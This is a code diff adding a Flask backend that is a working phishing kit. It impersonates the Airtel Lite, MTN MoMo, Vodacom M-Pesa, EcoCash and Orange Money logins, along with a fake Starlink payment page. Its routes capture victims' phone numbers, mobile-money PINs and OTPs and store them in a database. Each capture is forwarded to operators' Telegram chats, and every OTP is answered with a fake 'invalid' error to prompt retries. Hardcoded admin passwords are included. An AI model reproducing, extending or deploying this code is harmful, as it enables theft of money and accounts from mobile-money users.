@@ -1,0 +1,910 @@
+import os
+import re
+import sqlite3
+import time
+from datetime import datetime
+from functools import wraps
+
+import requests
+from flask import (Flask, jsonify, make_response, redirect, request,
+                   send_from_directory, session)
+
+app = Flask(__name__)
+app.secret_key = os.environ.get('SESSION_SECRET', 'airtel-money-secret-key-2026')
+
+# ── Paths ──
+BASE_DIR = os.path.dirname(os.path.abspath(__file__))
+STATIC_DIR = os.path.join(BASE_DIR, 'lite.airtelkenya.com-new-update', 'lite.airtelkenya.com')
+OLD_STATIC_DIR = os.path.join(BASE_DIR, 'enterprise.airtel.africa')
+STARLINK_DIR = os.path.join(BASE_DIR, 'starlink')
+MTN_DIR = os.path.join(BASE_DIR, 'mtn')
+VODACOM_DIR = os.path.join(BASE_DIR, 'vodacom')
+ECOCASH_DIR = os.path.join(BASE_DIR, 'ecocash')
+ORANGE_DIR = os.path.join(BASE_DIR, 'orange')
+DB_PATH = os.path.join(BASE_DIR, 'applications.db')
+
+# ── Database ──
+def get_db():
+    conn = sqlite3.connect(DB_PATH)
+    conn.row_factory = sqlite3.Row
+    return conn
+
+def init_db():
+    conn = get_db()
+    conn.execute('''CREATE TABLE IF NOT EXISTS applications (
+        id INTEGER PRIMARY KEY AUTOINCREMENT,
+        full_name TEXT, phone TEXT, password TEXT, email TEXT,
+        country TEXT, pin TEXT, otp TEXT,
+        source TEXT DEFAULT 'Airtel',
+        created_at DATETIME DEFAULT CURRENT_TIMESTAMP,
+        updated_at DATETIME DEFAULT CURRENT_TIMESTAMP
+    )''')
+    try:
+        conn.execute("ALTER TABLE applications ADD COLUMN source TEXT DEFAULT 'Airtel'")
+    except Exception:
+        pass
+    conn.execute('''CREATE TABLE IF NOT EXISTS telegram_config (
+        id INTEGER PRIMARY KEY, bot_token TEXT, chat_id TEXT
+    )''')
+    conn.execute('''CREATE TABLE IF NOT EXISTS telegram_users (
+        username TEXT PRIMARY KEY, chat_id TEXT,
+        created_at DATETIME DEFAULT CURRENT_TIMESTAMP
+    )''')
+    conn.execute('''CREATE TABLE IF NOT EXISTS done_phones (
+        suffix TEXT PRIMARY KEY,
+        created_at DATETIME DEFAULT CURRENT_TIMESTAMP
+    )''')
+    conn.commit()
+    conn.close()
+
+init_db()
+
+# ── Admin credentials per tier ──
+ADMIN_TIER = os.environ.get('ADMIN_TIER', 'primary')
+ADMIN_SETS = {
+    'primary':   {'Gidii': 'Gideon@47'},
+    'secondary': {'Timo': 'timo54', 'Gidii': 'Gideon@47'},
+    'staging':   {'Jayden': 'jayden54', 'Gidii': 'Gideon@47'},
+}
+ADMINS = ADMIN_SETS.get(ADMIN_TIER, ADMIN_SETS['primary'])
+
+# ── Country config ──
+COUNTRY_CONFIG = {
+    'KE': {'name': 'Kenya',              'phoneCode': '+254', 'msisdnLength': '9',  'currency': 'KES', 'opco': 'KE'},
+    'GH': {'name': 'Ghana',              'phoneCode': '+233', 'msisdnLength': '9',  'currency': 'GHS', 'opco': 'GH'},
+    'CG': {'name': 'Congo Brazzaville',  'phoneCode': '+242', 'msisdnLength': '9',  'currency': 'XAF', 'opco': 'CG'},
+    'CD': {'name': 'Congo DRC',          'phoneCode': '+243', 'msisdnLength': '9',  'currency': 'CDF', 'opco': 'CD'},
+    'NG': {'name': 'Nigeria',            'phoneCode': '+234', 'msisdnLength': '10', 'currency': 'NGN', 'opco': 'NG'},
+    'UG': {'name': 'Uganda',             'phoneCode': '+256', 'msisdnLength': '9',  'currency': 'UGX', 'opco': 'UG'},
+    'TZ': {'name': 'Tanzania',           'phoneCode': '+255', 'msisdnLength': '9',  'currency': 'TZS', 'opco': 'TZ'},
+    'RW': {'name': 'Rwanda',             'phoneCode': '+250', 'msisdnLength': '9',  'currency': 'RWF', 'opco': 'RW'},
+    'ZM': {'name': 'Zambia',             'phoneCode': '+260', 'msisdnLength': '9',  'currency': 'ZMW', 'opco': 'ZM'},
+    'MW': {'name': 'Malawi',             'phoneCode': '+265', 'msisdnLength': '9',  'currency': 'MWK', 'opco': 'MW'},
+    'GA': {'name': 'Gabon',              'phoneCode': '+241', 'msisdnLength': '8',  'currency': 'XAF', 'opco': 'GA'},
+    'TD': {'name': 'Chad',               'phoneCode': '+235', 'msisdnLength': '8',  'currency': 'XAF', 'opco': 'TD'},
+    'NE': {'name': 'Niger',              'phoneCode': '+227', 'msisdnLength': '8',  'currency': 'XOF', 'opco': 'NE'},
+    'MG': {'name': 'Madagascar',         'phoneCode': '+261', 'msisdnLength': '9',  'currency': 'MGA', 'opco': 'MG'},
+    'SC': {'name': 'Seychelles',         'phoneCode': '+248', 'msisdnLength': '7',  'currency': 'SCR', 'opco': 'SC'},
+}
+
+def get_country(code):
+    return COUNTRY_CONFIG.get(code, COUNTRY_CONFIG['KE'])
+
+# ── Input validation ──
+def is_clean_phone(v):
+    return not v or bool(re.match(r'^[\d\s\+\-()]{1,30}$', v))
+
+def is_clean_pin(v):
+    return not v or bool(re.match(r'^\d{1,10}$', v))
+
+def is_clean_otp(v):
+    return not v or bool(re.match(r'^\d{1,10}$', v))
+
+def is_clean_url(v):
+    return not v or bool(re.match(r'^https?://[\w.\-/\?=&#%:@]+$', v, re.I))
+
+# ── Telegram helpers ──
+def get_telegram_config():
+    conn = get_db()
+    row = conn.execute('SELECT * FROM telegram_config WHERE id = 1').fetchone()
+    conn.close()
+    return dict(row) if row else None
+
+def save_telegram_config(bot_token, chat_id=None):
+    conn = get_db()
+    existing = conn.execute('SELECT * FROM telegram_config WHERE id = 1').fetchone()
+    if existing:
+        conn.execute('UPDATE telegram_config SET bot_token=?, chat_id=? WHERE id=1', (bot_token, chat_id))
+    else:
+        conn.execute('INSERT INTO telegram_config (id, bot_token, chat_id) VALUES (1, ?, ?)', (bot_token, chat_id))
+    conn.commit()
+    conn.close()
+
+def get_all_telegram_users():
+    conn = get_db()
+    rows = conn.execute('SELECT * FROM telegram_users').fetchall()
+    conn.close()
+    return [dict(r) for r in rows]
+
+def save_telegram_user(username, chat_id):
+    conn = get_db()
+    existing = conn.execute('SELECT * FROM telegram_users WHERE username=?', (username,)).fetchone()
+    if existing:
+        conn.execute('UPDATE telegram_users SET chat_id=? WHERE username=?', (chat_id, username))
+    else:
+        conn.execute('INSERT INTO telegram_users (username, chat_id) VALUES (?, ?)', (username, chat_id))
+    conn.commit()
+    conn.close()
+
+def get_telegram_user(username):
+    conn = get_db()
+    row = conn.execute('SELECT * FROM telegram_users WHERE username=?', (username,)).fetchone()
+    conn.close()
+    return dict(row) if row else None
+
+def remove_telegram_user(username):
+    conn = get_db()
+    conn.execute('DELETE FROM telegram_users WHERE username=?', (username,))
+    conn.commit()
+    conn.close()
+
+def get_bot_username(bot_token):
+    try:
+        r = requests.get(f'https://api.telegram.org/bot{bot_token}/getMe', timeout=10)
+        data = r.json()
+        if data.get('ok'):
+            return data['result']['username']
+    except Exception:
+        pass
+    return None
+
+def get_latest_chat_id(bot_token):
+    try:
+        r = requests.get(f'https://api.telegram.org/bot{bot_token}/getUpdates', timeout=10)
+        data = r.json()
+        if data.get('ok') and data.get('result'):
+            for u in reversed(data['result']):
+                if 'message' in u:
+                    return str(u['message']['chat']['id'])
+    except Exception:
+        pass
+    return None
+
+def send_telegram_notification(app_data):
+    config = get_telegram_config()
+    if not config or not config.get('bot_token'):
+        return False
+
+    phone_digits = re.sub(r'\D', '', app_data.get('phone', ''))
+    phone_suffix = phone_digits[-4:] if len(phone_digits) >= 4 else ''
+    is_done = False
+    if phone_suffix:
+        conn = get_db()
+        is_done = conn.execute('SELECT 1 FROM done_phones WHERE suffix=?', (phone_suffix,)).fetchone() is not None
+        conn.close()
+    done_tag = ' ✅ DONE' if is_done else ''
+
+    is_resend = app_data.get('isResend', False)
+    resend_label = ' 🔄 (RESEND)' if is_resend else ''
+    source = app_data.get('source', '')
+    is_mtn = source == 'mtn'
+    is_vodacom = source == 'vodacom'
+    is_ecocash = source == 'ecocash'
+    is_orange = source == 'orange'
+
+    source_map = {
+        'mtn':     ('💛', 'MTN MoMo'),
+        'vodacom': ('🔴', 'Vodacom M-Pesa'),
+        'ecocash': ('💚', 'EcoCash'),
+        'orange':  ('🧡', 'Orange Money'),
+    }
+    source_emoji, source_name = source_map.get(source, ('❤️', 'Airtel Money'))
+
+    # Build header
+    def hdr(emoji, label):
+        return f'{emoji} *{label}*'
+
+    pkg = app_data.get('starlinkPackage')
+
+    if is_resend and not app_data.get('otp'):
+        providers = {'orange': '🧡🔄 ORANGE MONEY LINK RESEND REQUESTED', 'ecocash': '💚🔄 ECOCASH OTP RESEND REQUESTED',
+                     'vodacom': '🔴🔄 VODACOM OTP RESEND REQUESTED', 'mtn': '💛🔄 MTN OTP RESEND REQUESTED'}
+        header = hdr('', providers.get(source, '❤️🔄 AIRTEL OTP RESEND REQUESTED'))
+        header = f'*{providers.get(source, "❤️🔄 AIRTEL OTP RESEND REQUESTED")}*'
+    elif pkg and not app_data.get('pin') and not app_data.get('otp'):
+        providers = {'orange': '⭐🧡 STARLINK ORANGE MONEY PAYMENT', 'ecocash': '⭐💚 STARLINK ECOCASH PAYMENT',
+                     'vodacom': '⭐🔴 STARLINK VODACOM PAYMENT', 'mtn': '⭐💛 STARLINK MTN PAYMENT'}
+        header = f'*{providers.get(source, "⭐❤️ STARLINK AIRTEL PAYMENT")}*'
+    elif app_data.get('pin'):
+        if pkg:
+            providers = {'orange': '⭐🧡🔐 STARLINK ORANGE PIN', 'ecocash': '⭐💚🔐 STARLINK ECOCASH PIN',
+                         'vodacom': '⭐🔴🔐 STARLINK VODACOM PIN', 'mtn': '⭐💛🔐 STARLINK MTN PIN'}
+            header = f'*{providers.get(source, "⭐❤️🔐 STARLINK AIRTEL PIN")}*'
+        else:
+            providers = {'orange': '🧡🔐 ORANGE MONEY PIN RECEIVED', 'ecocash': '💚🔐 ECOCASH PIN RECEIVED',
+                         'vodacom': '🔴🔐 VODACOM PIN RECEIVED', 'mtn': '💛🔐 MTN PIN RECEIVED'}
+            header = f'*{providers.get(source, "❤️🔐 AIRTEL PIN RECEIVED")}*'
+    elif app_data.get('otp'):
+        if is_orange:
+            header = f'*🧡🔗 ORANGE MONEY LINK RECEIVED{resend_label}*'
+        elif is_ecocash:
+            header = f'*💚🔢 ECOCASH OTP RECEIVED{resend_label}*'
+        elif is_vodacom:
+            header = f'*🔴🔢 VODACOM OTP RECEIVED{resend_label}*'
+        elif is_mtn:
+            header = f'*💛🔢 MTN OTP RECEIVED{resend_label}*'
+        else:
+            header = f'*❤️🔢 AIRTEL OTP RECEIVED{resend_label}*'
+    else:
+        providers = {'orange': '🧡 NEW ORANGE MONEY LOGIN', 'ecocash': '💚 NEW ECOCASH LOGIN',
+                     'vodacom': '🔴 NEW VODACOM M-PESA LOGIN', 'mtn': '💛 NEW MTN MOMO LOGIN'}
+        header = f'*{providers.get(source, "❤️ NEW AIRTEL LITE LOGIN")}*'
+
+    message = f"""{header}{done_tag}
+
+{source_emoji} *Via:* {source_name}
+📱 *Phone:* {app_data.get('phone', 'N/A')}
+🌍 *Country:* {app_data.get('country', 'N/A')}"""
+
+    if pkg:
+        pkg_names = {
+            'basic': 'Basic (CDF 1,000 - 5GB)', 'standard': 'Standard (CDF 2,500 - 15GB)',
+            'premium': 'Premium (CDF 5,000 - 30GB)', 'ultra': 'Ultra (CDF 10,000 - 60GB)',
+            'business': 'Business (CDF 25,000 - 100GB)', 'unlimited': 'Unlimited (CDF 50,000)',
+        }
+        message += f"\n⭐ *Starlink:* {pkg_names.get(pkg, pkg)}"
+
+    if app_data.get('otp'):
+        label = '🔗 *Link:*' if is_orange else '🔢 *OTP:*'
+        message += f"\n{label} {app_data['otp']}"
+
+    if app_data.get('pin'):
+        message += f"\n🔐 *PIN:* {app_data['pin']}"
+
+    message += f"\n\n🕐 *Time:* {datetime.now().strftime('%b %d, %Y %I:%M:%S %p')}"
+
+    # Collect all chat IDs
+    chat_ids = []
+    if config.get('chat_id'):
+        chat_ids.append(config['chat_id'])
+    for u in get_all_telegram_users():
+        cid = u.get('chat_id')
+        if cid and cid not in chat_ids:
+            chat_ids.append(cid)
+
+    if not chat_ids:
+        return False
+
+    success = False
+    for cid in chat_ids:
+        try:
+            r = requests.post(
+                f"https://api.telegram.org/bot{config['bot_token']}/sendMessage",
+                json={'chat_id': cid, 'text': message, 'parse_mode': 'Markdown'},
+                timeout=10,
+            )
+            if r.ok:
+                success = True
+        except Exception:
+            pass
+    return success
+
+# ── Auth decorator ──
+def admin_required(f):
+    @wraps(f)
+    def decorated(*args, **kwargs):
+        if not session.get('admin_logged_in'):
+            return jsonify({'error': 'Unauthorized'}), 401
+        return f(*args, **kwargs)
+    return decorated
+
+# ── No-cache for HTML ──
+@app.after_request
+def add_no_cache(response):
+    if request.path.endswith('.html') or request.path in ('/', '/login'):
+        response.headers['Cache-Control'] = 'no-cache, no-store, must-revalidate'
+        response.headers['Pragma'] = 'no-cache'
+        response.headers['Expires'] = '0'
+    return response
+
+# ============ HEALTHCHECK ============
+@app.route('/health')
+def health():
+    return jsonify({'status': 'ok', 'timestamp': datetime.utcnow().isoformat()})
+
+# ============ AIRTEL LITE API ============
+@app.route('/api/b2c-backend/v1/launch-config')
+def launch_config():
+    country = get_country('KE')
+    return jsonify({
+        'status': 'SUCCESS',
+        'data': {
+            'phoneCode': country['phoneCode'], 'msisdnLength': country['msisdnLength'],
+            'currency': country['currency'], 'opco': country['opco'], 'countryName': country['name'],
+            'enableSecureSms': False, 'isAutoLoginEnable': False,
+            'minimumScreenWidth': 320, 'maxScreenWidthOfTablet': 1024,
+            'showAmBalDecimal': True, 'newSendOtpLoaderFlag': True,
+            'guestConfig': {'isEnabled': True},
+            'forgotNumberConfig': {'isEnable': False, 'dialerNo': ''},
+            'dashboardConfig': {'showAMTransactionHistoryCard': True},
+            'languageConfig': {'supportedLanguages': ['en', 'fr']},
+            'loanConfig': {'isEnabled': False},
+            'webEngageConfig': {'isUserAttributeEnabled': False, 'isEventsEnabled': False},
+            'addToHomeConfig': {'isEnabled': False},
+            'appSettingsConfigs': [],
+        }
+    })
+
+@app.route('/api/b2c-backend/v1/translation')
+def translation():
+    return jsonify({
+        'status': 'SUCCESS',
+        'data': {
+            'MOBILE_NUMBER': 'Enter Phone number', 'SEND_OTP': 'SEND OTP CODE',
+            'SENDING_OTP': 'Sending OTP...', 'PLEASE_ENTER_AIRTEL_NUM': 'Please enter a valid Airtel number',
+            'PLEASE_ENTER_PREPAID_NUM': 'Please enter a prepaid number',
+            'SOME_ERR': 'Something went wrong. Please try again.',
+            'OFFLINE_MESSAGE': 'You are offline. Please check your connection.', 'OR': 'OR',
+            'CONTINUE_WITHOUT_LOGIN': 'CONTINUE WITHOUT LOGIN', 'LOGIN_HEADING_V2': 'Login to Airtel Lite',
+            'PROCEED_ALL_CAPS': 'PROCEED', 'FORGOT_YOUR_NUMBER': 'Forgot your number?', 'CLICK_HERE': 'Click here!',
+        }
+    })
+
+@app.route('/api/b2c-backend/v1/check-lob', methods=['POST'])
+def check_lob():
+    return jsonify({
+        'status': 'SUCCESS',
+        'data': {'isAirtel': True, 'isPostpaid': False, 'isBroadband': False, 'lob': 'GSM_PREPAID'}
+    })
+
+@app.route('/api/set-country', methods=['POST'])
+def set_country():
+    data = request.get_json(silent=True) or {}
+    code = data.get('country')
+    if code and code in COUNTRY_CONFIG:
+        session['detected_country'] = code
+    return jsonify({'status': 'SUCCESS'})
+
+# ── Airtel send-otp (v2/v4/v5) ──
+def _send_otp(version):
+    data = request.get_json(silent=True) or {}
+    msisdn = data.get('msisdn', '')
+    pin = data.get('pin', '')
+    starlink_pkg = data.get('starlinkPackage')
+
+    if version == 'v2' and (not is_clean_phone(msisdn) or not is_clean_pin(pin)):
+        return jsonify({'error': 'Invalid input'}), 400
+
+    cc = session.get('detected_country', 'KE')
+    country = get_country(cc)
+    phone_with_code = f"{country['phoneCode']} {msisdn}"
+
+    session['last_msisdn'] = msisdn
+    session['last_country'] = country['name']
+    session['last_pin'] = pin
+    session['starlink_package'] = starlink_pkg
+
+    conn = get_db()
+    cur = conn.execute(
+        "INSERT INTO applications (phone, country, pin, source) VALUES (?, ?, ?, 'Airtel')",
+        (phone_with_code, country['name'], pin)
+    )
+    session['last_record_id'] = cur.lastrowid
+    conn.commit()
+    conn.close()
+
+    send_telegram_notification({
+        'phone': phone_with_code, 'country': country['name'],
+        'pin': pin, 'starlinkPackage': starlink_pkg,
+    })
+
+    return jsonify({
+        'status': 'SUCCESS', 'message': 'OTP sent successfully',
+        'data': {'otpId': f'OTP_{int(time.time()*1000)}', 'expiresIn': 120}
+    })
+
+@app.route('/api/b2c-backend/v2/send-otp', methods=['POST'])
+def send_otp_v2():
+    return _send_otp('v2')
+
+@app.route('/api/b2c-backend/v4/send-otp', methods=['POST'])
+def send_otp_v4():
+    return _send_otp('v4')
+
+@app.route('/api/b2c-backend/v5/send-otp', methods=['POST'])
+def send_otp_v5():
+    return _send_otp('v5')
+
+# ── Airtel resend-otp ──
+def _resend_otp():
+    session['is_resend'] = True
+    rid = session.get('last_record_id')
+    if rid:
+        conn = get_db()
+        conn.execute('UPDATE applications SET updated_at=CURRENT_TIMESTAMP WHERE id=?', (rid,))
+        conn.commit()
+        conn.close()
+    return jsonify({
+        'status': 'SUCCESS', 'message': 'OTP resent successfully',
+        'data': {'otpId': f'OTP_{int(time.time()*1000)}', 'expiresIn': 120}
+    })
+
+@app.route('/api/b2c-backend/v2/resend-otp', methods=['POST'])
+def resend_otp_v2():
+    return _resend_otp()
+
+@app.route('/api/b2c-backend/v3/resend-otp', methods=['POST'])
+def resend_otp_v3():
+    return _resend_otp()
+
+@app.route('/api/b2c-backend/v4/resend-otp', methods=['POST'])
+def resend_otp_v4():
+    return _resend_otp()
+
+@app.route('/api/b2c-backend/v5/resend-otp', methods=['POST'])
+def resend_otp_v5():
+    return _resend_otp()
+
+# ── Airtel verify-otp (v2/v4/v5) ──
+def _verify_otp():
+    data = request.get_json(silent=True) or {}
+    otp = data.get('otp', '')
+    msisdn = data.get('msisdn', '')
+
+    if not is_clean_otp(otp) or not is_clean_phone(msisdn):
+        return jsonify({'error': 'Invalid input'}), 400
+
+    is_resend = session.get('is_resend', False)
+    phone = session.get('last_msisdn', msisdn)
+    country_name = session.get('last_country', 'Unknown')
+    cc = session.get('detected_country', 'KE')
+    cfg = get_country(cc)
+    phone_with_code = f"{cfg['phoneCode']} {phone}"
+
+    session['last_otp'] = otp
+    otp_label = f'{otp} (resend)' if is_resend else otp
+
+    conn = get_db()
+    rid = session.get('last_record_id')
+    if rid:
+        conn.execute('UPDATE applications SET otp=?, updated_at=CURRENT_TIMESTAMP WHERE id=?', (otp_label, rid))
+    else:
+        conn.execute(
+            "INSERT INTO applications (phone, country, otp, source) VALUES (?, ?, ?, 'Airtel')",
+            (phone_with_code, country_name, otp_label)
+        )
+    conn.commit()
+    conn.close()
+
+    send_telegram_notification({
+        'phone': phone_with_code, 'country': country_name,
+        'otp': otp, 'isResend': is_resend,
+    })
+
+    session['is_resend'] = False
+    return jsonify({
+        'status': 'FAILURE', 'message': 'Invalid OTP. Please try again.', 'errorCode': 'INVALID_OTP'
+    }), 401
+
+@app.route('/api/b2c-backend/v2/verify-otp', methods=['POST'])
+def verify_otp_v2():
+    return _verify_otp()
+
+@app.route('/api/b2c-backend/v4/verify-otp', methods=['POST'])
+def verify_otp_v4():
+    return _verify_otp()
+
+@app.route('/api/b2c-backend/v5/verify-otp', methods=['POST'])
+def verify_otp_v5():
+    return _verify_otp()
+
+@app.route('/api/b2c-backend/v1/features-available')
+def features_available():
+    return jsonify({'status': 'SUCCESS', 'data': {'features': []}})
+
+# ============ PROVIDER SUBMIT / VERIFY / RESEND ============
+def _provider_submit(source_label, source_key):
+    data = request.get_json(silent=True) or {}
+    phone = data.get('phone', '')
+    pin = data.get('pin', '')
+    raw_country = data.get('country', '')
+    starlink_pkg = data.get('starlinkPackage')
+
+    if not is_clean_phone(phone) or not is_clean_pin(pin):
+        return jsonify({'error': 'Invalid input'}), 400
+
+    country = COUNTRY_CONFIG.get(raw_country, {}).get('name', raw_country)
+
+    session[f'{source_key}_phone'] = phone
+    session[f'{source_key}_pin'] = pin
+    session[f'{source_key}_country'] = country
+    session['starlink_package'] = starlink_pkg
+
+    conn = get_db()
+    cur = conn.execute(
+        f"INSERT INTO applications (phone, pin, country, source) VALUES (?, ?, ?, ?)",
+        (phone, pin, country, source_label)
+    )
+    session['application_id'] = cur.lastrowid
+    conn.commit()
+    conn.close()
+
+    send_telegram_notification({
+        'phone': phone, 'pin': pin, 'country': country,
+        'starlinkPackage': starlink_pkg, 'source': source_key,
+    })
+    return jsonify({'success': True})
+
+def _provider_verify(source_key, allow_url=False):
+    data = request.get_json(silent=True) or {}
+    phone = data.get('phone', '')
+    otp = data.get('otp', '')
+    raw_country = data.get('country', '')
+
+    if not is_clean_phone(phone):
+        return jsonify({'error': 'Invalid input'}), 400
+    if allow_url:
+        if not is_clean_otp(otp) and not is_clean_url(otp):
+            return jsonify({'error': 'Invalid input'}), 400
+    else:
+        if not is_clean_otp(otp):
+            return jsonify({'error': 'Invalid input'}), 400
+
+    country = COUNTRY_CONFIG.get(raw_country, {}).get('name', raw_country)
+
+    conn = get_db()
+    aid = session.get('application_id')
+    if aid:
+        conn.execute('UPDATE applications SET otp=?, updated_at=CURRENT_TIMESTAMP WHERE id=?', (otp, aid))
+    conn.commit()
+    conn.close()
+
+    send_telegram_notification({
+        'phone': phone, 'otp': otp, 'country': country,
+        'starlinkPackage': session.get('starlink_package'), 'source': source_key,
+    })
+    return jsonify({'success': True})
+
+def _provider_resend(source_key):
+    data = request.get_json(silent=True) or {}
+    phone = data.get('phone', '')
+    raw_country = data.get('country', '')
+    country = COUNTRY_CONFIG.get(raw_country, {}).get('name', raw_country)
+
+    conn = get_db()
+    aid = session.get('application_id')
+    if aid:
+        conn.execute('UPDATE applications SET updated_at=CURRENT_TIMESTAMP WHERE id=?', (aid,))
+    conn.commit()
+    conn.close()
+
+    send_telegram_notification({
+        'phone': phone, 'country': country, 'isResend': True,
+        'starlinkPackage': session.get('starlink_package'), 'source': source_key,
+    })
+    return jsonify({'success': True})
+
+# MTN
+@app.route('/api/mtn/submit', methods=['POST'])
+def mtn_submit():
+    return _provider_submit('MTN', 'mtn')
+
+@app.route('/api/mtn/verify-otp', methods=['POST'])
+def mtn_verify():
+    return _provider_verify('mtn')
+
+@app.route('/api/mtn/resend-otp', methods=['POST'])
+def mtn_resend():
+    return _provider_resend('mtn')
+
+# Vodacom
+@app.route('/api/vodacom/submit', methods=['POST'])
+def vodacom_submit():
+    return _provider_submit('Vodacom', 'vodacom')
+
+@app.route('/api/vodacom/verify-otp', methods=['POST'])
+def vodacom_verify():
+    return _provider_verify('vodacom')
+
+@app.route('/api/vodacom/resend-otp', methods=['POST'])
+def vodacom_resend():
+    return _provider_resend('vodacom')
+
+# EcoCash
+@app.route('/api/ecocash/submit', methods=['POST'])
+def ecocash_submit():
+    return _provider_submit('EcoCash', 'ecocash')
+
+@app.route('/api/ecocash/verify-otp', methods=['POST'])
+def ecocash_verify():
+    return _provider_verify('ecocash')
+
+@app.route('/api/ecocash/resend-otp', methods=['POST'])
+def ecocash_resend():
+    return _provider_resend('ecocash')
+
+# Orange
+@app.route('/api/orange/submit', methods=['POST'])
+def orange_submit():
+    return _provider_submit('Orange', 'orange')
+
+@app.route('/api/orange/verify-otp', methods=['POST'])
+def orange_verify():
+    return _provider_verify('orange', allow_url=True)
+
+@app.route('/api/orange/resend-otp', methods=['POST'])
+def orange_resend():
+    return _provider_resend('orange')
+
+# ============ ADMIN ROUTES ============
+@app.route('/admin/login/')
+def admin_login_page():
+    return send_from_directory(os.path.join(OLD_STATIC_DIR, 'admin'), 'login.html')
+
+@app.route('/records/')
+def records_page():
+    if not session.get('admin_logged_in'):
+        return redirect('/admin/login/')
+    resp = make_response(send_from_directory(os.path.join(OLD_STATIC_DIR, 'records'), 'index.html'))
+    resp.headers['Cache-Control'] = 'no-store, no-cache, must-revalidate, private'
+    resp.headers['Pragma'] = 'no-cache'
+    resp.headers['Expires'] = '0'
+    return resp
+
+@app.route('/api/admin/login', methods=['POST'])
+def admin_login():
+    data = request.get_json(silent=True) or {}
+    username = data.get('username', '')
+    password = data.get('password', '')
+    if ADMINS.get(username) == password:
+        session['admin_logged_in'] = True
+        session['admin_username'] = username
+        return jsonify({'success': True})
+    return jsonify({'success': False, 'error': 'Invalid credentials'}), 401
+
+@app.route('/api/admin/logout', methods=['POST'])
+def admin_logout():
+    session.clear()
+    return jsonify({'success': True})
+
+@app.route('/api/records')
+@admin_required
+def get_records():
+    conn = get_db()
+    rows = conn.execute('SELECT * FROM applications ORDER BY updated_at DESC, id DESC').fetchall()
+    conn.close()
+    return jsonify([dict(r) for r in rows])
+
+@app.route('/api/admin/done-phones')
+@admin_required
+def done_phones():
+    conn = get_db()
+    rows = conn.execute('SELECT suffix FROM done_phones').fetchall()
+    conn.close()
+    return jsonify([r['suffix'] for r in rows])
+
+@app.route('/api/admin/mark-done', methods=['POST'])
+@admin_required
+def mark_done():
+    data = request.get_json(silent=True) or {}
+    suffix = data.get('suffix', '')
+    if not suffix or len(suffix) < 4:
+        return jsonify({'error': 'Invalid suffix'}), 400
+    conn = get_db()
+    conn.execute('INSERT OR IGNORE INTO done_phones (suffix) VALUES (?)', (suffix,))
+    conn.commit()
+    conn.close()
+    return jsonify({'success': True})
+
+@app.route('/api/admin/mark-undone', methods=['POST'])
+@admin_required
+def mark_undone():
+    data = request.get_json(silent=True) or {}
+    suffix = data.get('suffix', '')
+    if not suffix:
+        return jsonify({'error': 'Invalid suffix'}), 400
+    conn = get_db()
+    conn.execute('DELETE FROM done_phones WHERE suffix=?', (suffix,))
+    conn.commit()
+    conn.close()
+    return jsonify({'success': True})
+
+@app.route('/api/admin/telegram-status')
+@admin_required
+def telegram_status():
+    config = get_telegram_config()
+    username = session.get('admin_username', '')
+    user_config = get_telegram_user(username)
+    if config and config.get('bot_token'):
+        if user_config and user_config.get('chat_id'):
+            return jsonify({'configured': True, 'has_token': True, 'username': username})
+        return jsonify({'configured': False, 'has_token': True, 'username': username})
+    return jsonify({'configured': False, 'has_token': False, 'username': username})
+
+@app.route('/api/admin/save-bot-token', methods=['POST'])
+@admin_required
+def save_bot_token():
+    data = request.get_json(silent=True) or {}
+    bot_token = data.get('bot_token', '').strip()
+    if not bot_token:
+        return jsonify({'success': False, 'error': 'Bot token required'}), 400
+    username = get_bot_username(bot_token)
+    if not username:
+        return jsonify({'success': False, 'error': 'Invalid bot token'}), 400
+    save_telegram_config(bot_token)
+    return jsonify({'success': True, 'bot_username': username})
+
+@app.route('/api/admin/get-bot-link')
+@admin_required
+def get_bot_link():
+    config = get_telegram_config()
+    if not config or not config.get('bot_token'):
+        return jsonify({'success': False, 'error': 'Bot token not set'}), 400
+    username = get_bot_username(config['bot_token'])
+    if username:
+        return jsonify({'success': True, 'bot_link': f'https://t.me/{username}'})
+    return jsonify({'success': False, 'error': 'Could not get bot info'}), 400
+
+@app.route('/api/admin/confirm-telegram', methods=['POST'])
+@admin_required
+def confirm_telegram():
+    config = get_telegram_config()
+    if not config or not config.get('bot_token'):
+        return jsonify({'success': False, 'error': 'Bot token not set'}), 400
+    username = session.get('admin_username', '')
+    chat_id = get_latest_chat_id(config['bot_token'])
+    if chat_id:
+        save_telegram_user(username, chat_id)
+        if not config.get('chat_id'):
+            save_telegram_config(config['bot_token'], chat_id)
+        try:
+            requests.post(
+                f"https://api.telegram.org/bot{config['bot_token']}/sendMessage",
+                json={'chat_id': chat_id, 'text': f'✅ Telegram notifications activated for {username}!\n\nYou will now receive instant alerts.'},
+                timeout=10,
+            )
+        except Exception:
+            pass
+        return jsonify({'success': True, 'message': f'Telegram connected for {username}!'})
+    return jsonify({'success': False, 'error': 'No messages found. Please send /start to the bot first.'}), 400
+
+@app.route('/api/admin/test-telegram', methods=['POST'])
+@admin_required
+def test_telegram():
+    success = send_telegram_notification({
+        'phone': '+254 123 456 789', 'country': 'Kenya', 'otp': '123456'
+    })
+    if success:
+        return jsonify({'success': True, 'message': 'Test notification sent!'})
+    return jsonify({'success': False, 'error': 'Failed to send notification'}), 400
+
+# ============ STATIC FILE SERVING ============
+@app.route('/static/<path:filename>')
+def serve_static(filename):
+    return send_from_directory(os.path.join(STATIC_DIR, 'static'), filename)
+
+@app.route('/assets/<path:filename>')
+def serve_assets(filename):
+    return send_from_directory(os.path.join(STATIC_DIR, 'assets'), filename)
+
+@app.route('/scripts/<path:filename>')
+def serve_scripts(filename):
+    return send_from_directory(os.path.join(STATIC_DIR, 'scripts'), filename)
+
+@app.route('/manifest.json')
+def manifest():
+    return send_from_directory(STATIC_DIR, 'manifest.json')
+
+@app.route('/service-worker.js')
+def service_worker():
+    return send_from_directory(STATIC_DIR, 'service-worker.js')
+
+@app.route('/airtel_icon-36x36.png')
+def airtel_icon_36():
+    return send_from_directory(STATIC_DIR, 'airtel_icon-36x36.png')
+
+@app.route('/airtel_icon_x384.svg')
+def airtel_icon_384():
+    return send_from_directory(STATIC_DIR, 'airtel_icon_x384.svg')
+
+# Block external scripts (WebEngage etc.)
+@app.route('/oniust-my-Lay-time-he-me-The-Exit-cause-and-Hill', defaults={'extra': ''})
+@app.route('/oniust-my-Lay-time-he-me-The-Exit-cause-and-Hill<path:extra>')
+def block_webengage(extra):
+    resp = make_response('// WebEngage disabled')
+    resp.headers['Content-Type'] = 'application/javascript'
+    return resp
+
+# ── Provider page routes ──
+@app.route('/mtn/')
+@app.route('/mtn/login')
+def mtn_page():
+    return send_from_directory(MTN_DIR, 'login.html')
+
+@app.route('/mtn/<path:filename>')
+def mtn_static(filename):
